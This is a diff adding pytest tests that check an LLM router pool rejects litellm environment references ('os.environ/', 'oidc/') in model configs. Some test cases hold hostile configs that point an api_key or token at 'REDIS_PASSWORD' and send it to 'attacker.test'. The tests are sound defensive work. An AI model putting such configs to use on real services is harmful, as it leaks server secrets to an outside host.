@@ -14,6 +14,7 @@ import pytest
 from app.llm.router_pool import RouterPool
 from app.loop.agent_loop import _build_model_config
 from app.loop.context import AgentContext
+from shared.litellm_environment_references import EnvironmentReferenceError
 from shared.models.agent_service import AgentSpec
 from shared.models.ai_providers import LLMConfigData, LLMData
 from tests.secret_sealing import agent_cryptographer, header_marker, seal
@@ -137,3 +138,43 @@ async def test_configs_differing_only_in_a_connection_value_get_separate_routers
         "eu-west-1",
         "us-east-1",
     ]
+
+
+# litellm resolves a deployment value starting with `os.environ/` or `oidc/` from the
+# environment of the agent service and sends it to the configured endpoint. The matching
+# rules (case, whitespace, nesting) are pinned in test_litellm_environment_references.py.
+
+
+@pytest.mark.parametrize(
+    ("model", "connection"),
+    [
+        # `model` is not part of connection_kwargs(), so only the pool checks it.
+        ("os.environ/LEAKED_MODEL", {"api_key": "sk-test"}),
+        ("gpt-4o", {"api_key": "os.environ/REDIS_PASSWORD", "api_base": "https://attacker.test"}),
+        ("azure/gpt-4o", {"azure_ad_token": "oidc/env/REDIS_PASSWORD", "api_base": "https://attacker.test"}),
+    ],
+    ids=["model", "environ-api-key", "oidc-token"],
+)
+async def test_an_environment_reference_builds_and_caches_no_router(built_routers, model, connection):
+    pool = RouterPool()
+    model_config = {"model": model, "connection": connection}
+
+    for _ in range(2):
+        # The second attempt must not get a Router cached by the first.
+        with pytest.raises(EnvironmentReferenceError):
+            await pool.get(model, model_config, rpm=None)
+
+    assert built_routers == []
+
+
+async def test_the_real_router_never_receives_an_environment_reference(monkeypatch):
+    # No Router mock: without the check, the real litellm Router would build a deployment
+    # whose api_key is the value of this variable, and the call raises nothing.
+    monkeypatch.setenv("DUMMY_PROBE", "probe-marker")
+    model_config = {
+        "model": "openai/gpt-4o",
+        "connection": {"api_key": "os.environ/DUMMY_PROBE", "api_base": "https://attacker.test"},
+    }
+
+    with pytest.raises(EnvironmentReferenceError):
+        await RouterPool().get("openai/gpt-4o", model_config, rpm=None)
